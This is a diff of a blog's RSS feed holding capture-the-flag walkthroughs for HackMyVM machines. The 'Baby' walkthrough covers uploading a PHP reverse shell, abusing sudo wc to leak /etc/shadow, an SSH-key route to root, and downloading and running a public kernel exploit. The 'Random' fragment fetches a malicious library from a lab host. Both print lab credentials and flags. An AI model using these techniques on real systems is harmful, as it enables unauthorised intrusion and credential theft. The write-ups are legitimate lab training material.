+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget http://10.0.0.1:8000/librooter.so -O /lib/librooter.so
+</span></span><span style="display:flex;"><span>/home/alan/random <span style="color:#ae81ff">1</span>
+</span></span></code></pre></div><p>After several attempts, the hijacked function executed and provided a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/random/28.png"></p>
+<p><img alt="Root verification" loading="lazy" src="/images/hmv/random/29.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>eleanor:ladybug
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:ihevathapowah
+</span></span><span style="display:flex;"><span>root:howiarrivedhere
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Baby - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/baby/</link>
       <pubDate>Sat, 21 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/baby/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;HackMyVm&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.0.0.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.0.0.4&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed services, gain initial access by uploading a PHP reverse shell through a publicly accessible file manager, and escalate privileges by abusing permissive &lt;code&gt;sudo&lt;/code&gt; rules configured for several local users.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;hosts-entry&#34;&gt;Hosts Entry&lt;/h3&gt;
-&lt;p&gt;I added the machine name to &lt;code&gt;/etc/hosts&lt;/code&gt;:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;echo &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;10.0.0.4 baby.hmv&amp;#34;&lt;/span&gt; | sudo tee -a /etc/hosts
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.0.0.4 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack OpenSSH 8.4p1 Debian 5+deb11u3 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   3072 f6:a3:b6:78:c4:62:af:44:bb:1a:a0:0c:08:6b:98:f7 (RSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDRmicDuAIhDTuUUa37WCIEK2z2F1aDUtiJpok20zMzkbe1B41ZvvydX3JHjf7mgl0F/HRQlGHiA23Il+dwr0YbbBa2ggd5gDl95RSHhuUff/DIC10OFbP3YU8A4ItFb8pR6dN8jr+zU1SZvfx6FWApSkTJmeLPq9PN889+ibvckJcOMqrm1Y05FW2VCWn8QRvwivnuW7iU51IVz7arFe8JShXOLu0ANNqZEXyJyWjaK+MqyOK6ZtoWdyinEQFua81+tBZuvS+qb+AG15/h5hBsS/tUgVk5SieY6cCRvkYFHB099e1ggrigfnN4Kq2GvzRUYkegjkPzJFQ7BhPyxT/kDKrlVcLX54sXrp0poU5R9SqSnnESXVM4HQfjIIjTrJFufc2nBF+4f8dH3qtQ+jJkcPEKNVSKKEDULEk1BSBdokhh1GidxQY7ok+hEb9/wPmo6RBeb1d5t11SP8R5UHyI/yucRpS2M8hpBaovJv8pX1VwpOz3tUDJWCpkB3K8HDk=
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 bb:e8:a2:31:d4:05:a9:c9:31:ff:62:f6:32:84:21:9d (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBI2Hl4ZEYgnoDQflo03hI6346mXex6OPxHEjxDufHbkQZVosDPFwZttA8gloBLYLtvDVo9LZZwtv7F/EIiQoIHE=
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 3b:ae:34:64:4f:a5:75:b9:4a:b9:81:f9:89:76:99:eb (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILRLvZKpSJkETalR4sqzJOh8a4ivZ8wGt1HfdV3OMNY1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack Apache httpd 2.4.62 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html; charset=UTF-8).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.62 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Baby machine (Easy Linux).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>HackMyVm</code></li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.0.0.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.0.0.4</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed services, gain initial access by uploading a PHP reverse shell through a publicly accessible file manager, and escalate privileges by abusing permissive <code>sudo</code> rules configured for several local users.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="hosts-entry">Hosts Entry</h3>
+<p>I added the machine name to <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;10.0.0.4 baby.hmv&#34;</span> | sudo tee -a /etc/hosts
+</span></span></code></pre></div><h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.0.0.4 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack OpenSSH 8.4p1 Debian 5+deb11u3 (protocol 2.0)
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   3072 f6:a3:b6:78:c4:62:af:44:bb:1a:a0:0c:08:6b:98:f7 (RSA)
+</span></span><span style="display:flex;"><span>| ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDRmicDuAIhDTuUUa37WCIEK2z2F1aDUtiJpok20zMzkbe1B41ZvvydX3JHjf7mgl0F/HRQlGHiA23Il+dwr0YbbBa2ggd5gDl95RSHhuUff/DIC10OFbP3YU8A4ItFb8pR6dN8jr+zU1SZvfx6FWApSkTJmeLPq9PN889+ibvckJcOMqrm1Y05FW2VCWn8QRvwivnuW7iU51IVz7arFe8JShXOLu0ANNqZEXyJyWjaK+MqyOK6ZtoWdyinEQFua81+tBZuvS+qb+AG15/h5hBsS/tUgVk5SieY6cCRvkYFHB099e1ggrigfnN4Kq2GvzRUYkegjkPzJFQ7BhPyxT/kDKrlVcLX54sXrp0poU5R9SqSnnESXVM4HQfjIIjTrJFufc2nBF+4f8dH3qtQ+jJkcPEKNVSKKEDULEk1BSBdokhh1GidxQY7ok+hEb9/wPmo6RBeb1d5t11SP8R5UHyI/yucRpS2M8hpBaovJv8pX1VwpOz3tUDJWCpkB3K8HDk=
+</span></span><span style="display:flex;"><span>|   256 bb:e8:a2:31:d4:05:a9:c9:31:ff:62:f6:32:84:21:9d (ECDSA)
+</span></span><span style="display:flex;"><span>| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBI2Hl4ZEYgnoDQflo03hI6346mXex6OPxHEjxDufHbkQZVosDPFwZttA8gloBLYLtvDVo9LZZwtv7F/EIiQoIHE=
+</span></span><span style="display:flex;"><span>|   256 3b:ae:34:64:4f:a5:75:b9:4a:b9:81:f9:89:76:99:eb (ED25519)
+</span></span><span style="display:flex;"><span>|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILRLvZKpSJkETalR4sqzJOh8a4ivZ8wGt1HfdV3OMNY1
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack Apache httpd 2.4.62 ((Debian))
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html; charset=UTF-8).
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.62 (Debian)
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li><strong>22</strong> - SSH</li>
+<li><strong>80</strong> - Apache HTTP Server</li>
+</ul>
+<p>The web application became the primary attack surface.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to <code>http://baby.hmv</code> opened a simple file manager with no authentication. The page footer identified it as <strong>simple php filemanager</strong> by <code>jcampbell1</code>.</p>
+<p><img alt="HTTP file manager" loading="lazy" src="/images/hmv/baby/http.png"></p>
+<p>Checking the page source revealed a GitHub link pointing to the project author:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>https://github.com/jcampbell1
+</span></span></code></pre></div><p><img alt="GitHub link" loading="lazy" src="/images/hmv/baby/github_page.png"></p>
+<p>The account had no public repositories, so the link did not lead directly to an exploit. The important detail was that the web server was running a writable PHP file manager.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="php-file-upload">PHP File Upload</h3>
+<p>Since the file manager allowed arbitrary files to be uploaded, I created a PHP reverse shell pointing back to my machine and uploaded it as <code>rev.php</code>.</p>
+<p><img alt="Uploaded reverse shell" loading="lazy" src="/images/hmv/baby/upload_rev.png"></p>
+<p>With a listener running, I requested the uploaded file directly:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc -lvnp <span style="color:#ae81ff">4444</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://baby.hmv/rev.php
+</span></span></code></pre></div><p><img alt="Reverse shell URL" loading="lazy" src="/images/hmv/baby/upload_rev_url.png"></p>
+<p>The listener received a shell as <strong>www-data</strong>.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data-enumeration">www-data Enumeration</h3>
+<p>I started by checking which users existed on the machine.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root:x:0:0:root:/root:/bin/bash
+</span></span><span style="display:flex;"><span>welcome:x:1000:1000:,,,:/home/welcome:/bin/bash
+</span></span><span style="display:flex;"><span>aaa:x:1001:1001:pa**wd -&gt; root:/home/aaa:/bin/bash
+</span></span><span style="display:flex;"><span>bbb:x:1002:1002:,,,:/home/bbb:/bin/bash
+</span></span><span style="display:flex;"><span>ccc:x:1003:1003:,,,:/home/ccc:/bin/bash
+</span></span></code></pre></div><p><img alt="Users" loading="lazy" src="/images/hmv/baby/etc_passwd.png"></p>
+<p>The GECOS field for <code>aaa</code> contained the hint:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>pa**wd -&gt; root
+</span></span></code></pre></div><p>This suggested that the password for <code>aaa</code> was <code>root</code>, and that the same password might work for the other users.</p>
+<p>Checking <code>/home</code> showed three user directories, but none were accessible as <code>www-data</code>.</p>
+<p><img alt="Home directories" loading="lazy" src="/images/hmv/baby/homes.png"></p>
+<hr>
+<h3 id="www-data--aaa">www-data → aaa</h3>
+<p>Using the password from the hint, I switched to <code>aaa</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su aaa
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># password: root</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>aaa
+</span></span></code></pre></div><p><img alt="su aaa" loading="lazy" src="/images/hmv/baby/su_aaa.png"></p>
+<p>Checking sudo permissions revealed that <code>aaa</code> could run <code>wc</code> as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>User aaa may run the following commands on Baby:
+</span></span><span style="display:flex;"><span>    (ALL) NOPASSWD: /usr/bin/wc
+</span></span></code></pre></div><p><img alt="sudo aaa" loading="lazy" src="/images/hmv/baby/sudo_aaa.png"></p>
+<p>Because <code>wc</code> prints the contents of the file it reads, it can be used as a file reader when executed through sudo. I used it to dump <code>/etc/shadow</code> and the root flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo wc -l /etc/shadow
+</span></span><span style="display:flex;"><span>sudo -u root wc --files0-from /etc/shadow
+</span></span><span style="display:flex;"><span>sudo -u root wc --files0-from /root/root.txt
+</span></span></code></pre></div><p>The last command treated the flag as a filename and leaked it in the error message. Reading <code>/root/root.txt</code> directly with <code>cat</code> failed, as expected, because the file is root-only.</p>
+<p><img alt="Root flag as aaa" loading="lazy" src="/images/hmv/baby/aaa_root_flag.png"></p>
+<hr>
+<h3 id="www-data--bbb">www-data → bbb</h3>
+<p>The same password also worked for <code>bbb</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su bbb
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># password: root</span>
+</span></span></code></pre></div><p><img alt="su bbb" loading="lazy" src="/images/hmv/baby/su_bbb.png"></p>
+<p>The sudo configuration for <code>bbb</code> allowed <code>ls</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>User bbb may run the following commands on Baby:
+</span></span><span style="display:flex;"><span>    (ALL) NOPASSWD: /usr/bin/ls
+</span></span></code></pre></div><p><img alt="sudo bbb" loading="lazy" src="/images/hmv/baby/sudo_bbb.png"></p>
+<p>While <code>ls</code> is not a direct file reader, running it as root allowed me to list the contents of root&rsquo;s home directory and SSH directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root ls -la /root/
+</span></span><span style="display:flex;"><span>sudo -u root ls -la /root/.ssh/
+</span></span></code></pre></div><p><img alt="Root directory" loading="lazy" src="/images/hmv/baby/slash_root.png"></p>
+<p>The <code>/root/.ssh/</code> directory was empty, so there was no private key to use.</p>
+<p><img alt="Root SSH directory" loading="lazy" src="/images/hmv/baby/slash_root_ssh.png"></p>
+<hr>
+<h3 id="www-data--ccc">www-data → ccc</h3>
+<p>The password <code>root</code> worked for <code>ccc</code> as well.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su ccc
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># password: root</span>
+</span></span></code></pre></div><p><img alt="su ccc" loading="lazy" src="/images/hmv/baby/su_ccc.png"></p>
+<p>The sudo rule for <code>ccc</code> allowed a custom script:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>User ccc may run the following commands on Baby:
+</span></span><span style="display:flex;"><span>    (ALL) NOPASSWD: /opt/ccc.sh
+</span></span></code></pre></div><p><img alt="sudo ccc" loading="lazy" src="/images/hmv/baby/sudo_ccc.png"></p>
+<p>The script was owned by <code>root</code> with mode <code>0700</code>, so <code>ccc</code> could not read it.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /opt/ccc.sh
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># cat: /opt/ccc.sh: Permission denied</span>
+</span></span><span style="display:flex;"><span>ls -la /opt/ccc.sh
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># -rwx------ 1 root root 69 Oct 12  2025 /opt/ccc.sh</span>
+</span></span></code></pre></div><p><img alt="ccc.sh permissions" loading="lazy" src="/images/hmv/baby/ccc.sh.png"></p>
+<p>Running it produced a useful error.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /opt/ccc.sh
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>cp: cannot stat &#39;/home/ccc/.ssh/id_rsa.pub&#39;: No such file or directory
+</span></span></code></pre></div><p><img alt="ccc.sh error" loading="lazy" src="/images/hmv/baby/sudo_cc_error.png"></p>
+<p>The error revealed that the script copied <code>ccc</code>&rsquo;s public SSH key somewhere, most likely into root&rsquo;s <code>authorized_keys</code>. I generated a key pair for <code>ccc</code> and ran the script again.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh-keygen
+</span></span></code></pre></div><p><img alt="Generate SSH key" loading="lazy" src="/images/hmv/baby/ccc_gen_ssh.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /opt/ccc.sh
+</span></span><span style="display:flex;"><span>ssh root@localhost -i .ssh/id_rsa
+</span></span></code></pre></div><p>The public key had been installed for root, so SSH authentication succeeded and provided a root shell.</p>
+<p><img alt="ccc to root" loading="lazy" src="/images/hmv/baby/ccc_to_root.png"></p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/baby/root.png"></p>
+<hr>
+<h3 id="welcome-account">welcome Account</h3>
+<p>The <code>welcome</code> account had a password that was recovered through brute forcing:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:todd
+</span></span></code></pre></div><p><img alt="SSH as welcome" loading="lazy" src="/images/hmv/baby/ssh_welcome.png"></p>
+<p>However, the account had no sudo permissions and no home directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span><span style="display:flex;"><span>cd
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Sorry, user welcome may not run sudo on Baby.
+</span></span><span style="display:flex;"><span>-bash: cd: /home/welcome: No such file or directory
+</span></span></code></pre></div><p><img alt="welcome has nothing" loading="lazy" src="/images/hmv/baby/welcome_to_nothing.png"></p>
+<hr>
+<h2 id="cve-checks">CVE Checks</h2>
+<h3 id="pack2theroot">Pack2TheRoot</h3>
+<p>LinPEAS flagged PackageKit as vulnerable to <strong>CVE-2026-41651 (Pack2TheRoot)</strong>.</p>
+<p><img alt="LinPEAS Pack2TheRoot" loading="lazy" src="/images/hmv/baby/linpeas_pack2root.png"></p>
+<p>I tried the public exploit, but the race condition failed on this system.</p>
+<p><img alt="Pack2TheRoot failed" loading="lazy" src="/images/hmv/baby/pack2root_failed.png"></p>
+<h3 id="copy-fail-c">copy-fail-c</h3>
+<p>Since the machine had <code>gcc</code> and <code>make</code>, I also tested the <strong>copy-fail-c</strong> exploit.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget https://github.com/tgies/copy-fail-c/archive/refs/heads/main.zip
+</span></span><span style="display:flex;"><span>unzip main.zip
+</span></span><span style="display:flex;"><span>cd copy-fail-c-main
+</span></span><span style="display:flex;"><span>make
+</span></span><span style="display:flex;"><span>./exploit-passwd noLibc/ payload vulnerable
+</span></span></code></pre></div><p>The exploit succeeded and produced a root shell, which was used to read <code>/root/root.txt</code> directly.</p>
+<p><img alt="copy-fail-c" loading="lazy" src="/images/hmv/baby/copy_fail.png"></p>
+<p>This was an alternative path to the same result; the intended route was through the <code>sudo</code> misconfigurations.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>aaa:root
+</span></span><span style="display:flex;"><span>bbb:root
+</span></span><span style="display:flex;"><span>ccc:root
+</span></span><span style="display:flex;"><span>welcome:todd
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{root-7ed9295c3bdb1aaf2b427b64942b40fb}
+</span></span><span style="display:flex;"><span>root:flag{user-b8694d827c0f13f22ed3bc610c19ec15}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Lower7 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/lower7/</link>
       <pubDate>Tue, 03 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/lower7/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;VulNyx&lt;/code&gt;&lt;/li&gt;
